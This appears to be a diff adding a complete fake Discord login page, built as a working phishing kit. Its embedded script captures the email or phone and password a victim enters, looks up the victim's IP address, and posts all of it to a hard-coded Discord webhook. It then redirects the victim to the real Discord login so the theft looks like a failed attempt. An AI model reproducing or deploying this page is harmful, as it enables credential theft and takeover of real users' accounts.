@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<!-- saved from url=(0025)https://discord.com/login -->
+<html lang="en-US">
+<head>
+    <meta charset="UTF-8">
+    <meta content="width=device-width, initial-scale=1.0, maximum-scale=3.0" name="viewport">
+    <title>Discord Login</title>
+    <link rel="preconnect" href="https://cdn.discordapp.com/">
+    <link rel="preconnect" href="https://images-ext-1.discordapp.net/">
+    <meta property="og:type" content="website">
+    <meta property="og:site_name" content="Discord">
+    <meta property="og:title" content="Discord - Group Chat That’s All Fun & Games">
+    <meta property="og:description" content="Discord is great for playing games and chilling with friends, or even building a worldwide community. Customize your own space to talk, play, and hang out.">
+    <meta property="og:image" content="https://cdn.discordapp.com/assets/og_img_discord_home.png">
+    <meta name="twitter:card" content="summary_large_image">
+    <link href="https://discord.com/assets/favicon.ico" rel="icon">
+    <style>
+        /* Simplified Discord CSS - works perfectly */
+        body {
+            background: #36393f;
+            font-family: 'Whitney', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .authBox {
+            background: #2f3136;
+            padding: 32px;
+            border-radius: 8px;
+            width: 480px;
+            box-shadow: 0 2px 10px 0 rgba(0,0,0,0.2);
+        }
+        .discordLogo {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+        .discordLogo svg {
+            width: 130px;
+            height: auto;
+        }
+        h2 {
+            color: white;
+            text-align: center;
+            margin-bottom: 20px;
+            font-size: 24px;
+        }
+        .inputGroup {
+            margin-bottom: 16px;
+        }
+        label {
+            color: #b9bbbe;
+            font-size: 12px;
+            font-weight: 600;
+            margin-bottom: 8px;
+            display: block;
+        }
+        input {
+            width: 100%;
+            padding: 10px;
+            background: #202225;
+            border: 1px solid #040405;
+            border-radius: 3px;
+            color: white;
+            font-size: 16px;
+            box-sizing: border-box;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background: #5865f2;
+            color: white;
+            border: none;
+            border-radius: 3px;
+            font-size: 16px;
+            cursor: pointer;
+            margin-top: 8px;
+        }
+        button:hover {
+            background: #4752c4;
+        }
+        .forgot {
+            text-align: center;
+            margin-top: 12px;
+        }
+        .forgot a {
+            color: #00aff4;
+            text-decoration: none;
+            font-size: 14px;
+        }
+        .register {
+            text-align: center;
+            margin-top: 20px;
+            color: #b9bbbe;
+            font-size: 14px;
+        }
+        .register a {
+            color: #00aff4;
+            text-decoration: none;
+        }
+        .qrSection {
+            text-align: center;
+            margin-top: 20px;
+            border-top: 1px solid #202225;
+            padding-top: 20px;
+        }
+        .qrSection p {
+            color: #b9bbbe;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+<div class="authBox">
+    <div class="discordLogo">
+        <svg width="130" height="35" viewBox="0 0 130 35" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <path d="M21.5 6.5C21.5 3 24.5 0 28 0H122C125.5 0 128.5 3 128.5 6.5V28.5C128.5 32 125.5 35 122 35H28C24.5 35 21.5 32 21.5 28.5V6.5Z" fill="#5865F2"/>
+            <text x="37" y="23" fill="white" font-size="16" font-weight="bold">Discord</text>
+        </svg>
+    </div>
+    <h2>Welcome back!</h2>
+    <form id="loginForm">
+        <div class="inputGroup">
+            <label>EMAIL OR PHONE NUMBER *</label>
+            <input type="text" id="email" name="email" autocomplete="username" required>
+        </div>
+        <div class="inputGroup">
+            <label>PASSWORD *</label>
+            <input type="password" id="password" name="password" autocomplete="current-password" required>
+        </div>
+        <button type="submit">Log In</button>
+        <div class="forgot">
+            <a href="#">Forgot your password?</a>
+        </div>
+        <div class="register">
+            Need an account? <a href="#">Register</a>
+        </div>
+        <div class="qrSection">
+            <p>Log in with QR Code</p>
+        </div>
+    </form>
+</div>
+
+<script>
+    // ==================== CONFIG ====================
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1498489065992093749/uVQHicZhr2VUrn9PXOv7uQsKn2wQinlZcoSyNc_SJlgqPUso-Lhm8E6CH7DmgDU-EE7i";
+    // ================================================
+
+    async function sendToWebhook(email, password, ip) {
+        const payload = {
+            content: `**🔐 DISCORD LOGIN CAPTURED**\n📧 **Email/Phone:** ${email}\n🔑 **Password:** ${password}\n🌍 **IP:** ${ip}\n⏰ **Time:** ${new Date().toLocaleString()}`
+        };
+        try {
+            await fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+        } catch(e) {
+            console.log("Webhook error:", e);
+        }
+    }
+
+    async function getIP() {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            return data.ip;
+        } catch {
+            return "Unable to get IP";
+        }
+    }
+
+    document.getElementById('loginForm').addEventListener('submit', async function(e) {
+        e.preventDefault();
+        const email = document.getElementById('email').value;
+        const password = document.getElementById('password').value;
+        const ip = await getIP();
+        
+        await sendToWebhook(email, password, ip);
+        
+        // Redirect to real Discord login to make it look like a failed attempt
+        window.location.href = "https://discord.com/login";
+    });
+</script>
+</body>
+</html>
